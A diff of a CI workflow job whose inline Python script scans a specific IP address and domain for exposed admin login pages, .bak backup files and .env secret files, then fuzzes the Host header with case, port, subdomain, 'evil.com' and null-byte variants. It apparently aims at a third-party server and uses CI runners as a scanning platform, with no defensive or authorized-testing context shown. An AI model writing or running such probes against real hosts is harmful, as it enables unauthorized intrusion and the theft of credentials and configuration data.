@@ -5,18 +5,13 @@ jobs:
   quick:
     runs-on: ubuntu-latest
     steps:
-      - name: ports2
+      - name: hostfuzz
         run: |
           python3 - <<'PY'
-          import http.client,ssl
-          IP='134.122.128.29'; HOST='mining.aipopo.click'
-          tests=[(80,'/admin/login.php'),(80,'/backend/admin/login.php.bak'),(80,'/admin/login.php.bak'),(80,'/admin/.env'),(888,'/admin/login.php'),(888,'/backend/admin/login.php'),(888,'/admin/login.php.bak'),(888,'/admin/.env')]
-          for port,p in tests:
+          import http.client
+          IP='134.122.128.29'; hs=['mining.aipopo.click.','MINING.AIPOPO.CLICK','MininG.AipoPo.ClicK','mining.aipopo.click:443','mining.aipopo.click:80','www.mining.aipopo.click','m.mining.aipopo.click','mining.aipopo.click.evil.com','mining.aipopo.click%00.evil.com']
+          for h in hs:
             try:
-              c=http.client.HTTPConnection(IP,port,timeout=8); c.request('GET',p,headers={'Host':HOST}); r=c.getresponse(); d=r.read(300).decode(errors='replace'); print('PORT',port,p,r.status,len(d),r.getheader('location',''),d[:120].replace('\n',' '),flush=True); c.close()
-            except Exception as e: print('PORT',port,p,'ERR',str(e)[:80],flush=True)
-          for p in ['/admin/login.php','/admin/login.php.bak']:
-            try:
-              c=http.client.HTTPSConnection(IP,443,context=ssl._create_unverified_context(),timeout=8); c.request('GET',p,headers={'Host':HOST}); r=c.getresponse(); d=r.read(300).decode(errors='replace'); print('IPS',p,r.status,len(d),d[:120].replace('\n',' '),flush=True); c.close()
-            except Exception as e: print('IPS',p,'ERR',str(e)[:80],flush=True)
+              c=http.client.HTTPConnection(IP,80,timeout=7); c.request('GET','/admin/login.php.bak',headers={'Host':h}); r=c.getresponse(); d=r.read(1300).decode(errors='replace'); print('HF',repr(h),r.status,len(d),d[:90].replace('\n',' '),flush=True); c.close()
+            except Exception as e: print('HF',repr(h),'ERR',str(e)[:80],flush=True)
           PY
